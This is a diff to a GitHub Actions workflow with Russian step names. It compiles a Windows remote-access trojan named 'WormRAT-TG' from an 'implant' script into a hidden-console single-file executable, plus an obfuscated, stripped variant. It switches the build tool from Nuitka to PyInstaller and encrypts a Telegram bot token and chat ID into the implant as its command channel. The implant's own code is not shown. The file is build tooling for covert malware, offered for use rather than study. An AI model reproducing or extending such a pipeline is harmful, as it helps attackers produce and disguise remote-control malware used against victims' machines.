@@ -13,7 +13,7 @@ on:
         type: string
 
 jobs:
-  build-nuitka:
+  build-pyinstaller:
     runs-on: windows-latest
     steps:
       - uses: actions/checkout@v4
@@ -27,14 +27,18 @@ jobs:
         run: |
           python -m pip install --upgrade pip
           pip install -r implant/requirements.txt
-          pip install nuitka
+          pip install pyinstaller
 
-      - name: Сборка exe (Nuitka + XOR)
+      - name: Шифрование настроек
         env:
           WORM_TG_TOKEN: ${{ github.event.inputs.tg_token }}
           WORM_TG_CHAT: ${{ github.event.inputs.tg_chat }}
         run: |
-          python build.py
+          python -c "import os; os.makedirs('build_tmp', exist_ok=True); from build import зашифровать; data=open('implant/implant.py',encoding='utf-8').read(); data=data.replace('ВСТАВЬ_TOKEN_B64', зашифровать(os.environ['WORM_TG_TOKEN'])).replace('ВСТАВЬ_CHAT_B64', зашифровать(os.environ['WORM_TG_CHAT'])); open('build_tmp/implant_enc.py','w',encoding='utf-8').write(data)"
+
+      - name: Сборка exe (PyInstaller)
+        run: |
+          pyinstaller --onefile --noconsole --name WormRAT-TG --distpath dist --workpath build_pyi --specpath build_pyi build_tmp/implant_enc.py
 
       - name: Подготовка артефактов
         run: |
@@ -46,7 +50,7 @@ jobs:
           name: WormRAT-TG-win64
           path: out/WormRAT-TG.exe
 
-  build-nuitka-hardened:
+  build-pyinstaller-hardened:
     runs-on: windows-latest
     steps:
       - uses: actions/checkout@v4
@@ -60,7 +64,7 @@ jobs:
         run: |
           python -m pip install --upgrade pip
           pip install -r implant/requirements.txt
-          pip install nuitka
+          pip install pyinstaller
 
       - name: Шифрование настроек
         env:
@@ -69,9 +73,9 @@ jobs:
         run: |
           python -c "import os; os.makedirs('build_tmp', exist_ok=True); from build import зашифровать; data=open('implant/implant.py',encoding='utf-8').read(); data=data.replace('ВСТАВЬ_TOKEN_B64', зашифровать(os.environ['WORM_TG_TOKEN'])).replace('ВСТАВЬ_CHAT_B64', зашифровать(os.environ['WORM_TG_CHAT'])); open('build_tmp/implant_enc.py','w',encoding='utf-8').write(data)"
 
-      - name: Сборка exe (Nuitka, hardened)
+      - name: Сборка exe (PyInstaller, stripped)
         run: |
-          python -m nuitka --onefile --standalone --windows-console-mode=disable --output-dir=dist_hard --output-filename=WormRAT-TG-Obf.exe --remove-output --assume-yes-for-downloads --lto=yes --python-flag=no_docstrings,no_asserts build_tmp/implant_enc.py
+          pyinstaller --onefile --noconsole --name WormRAT-TG-Obf --distpath dist_hard --workpath build_pyi_hard --specpath build_pyi_hard --strip --upx-dir= build_tmp/implant_enc.py
 
       - name: Подготовка артефактов
         run: |
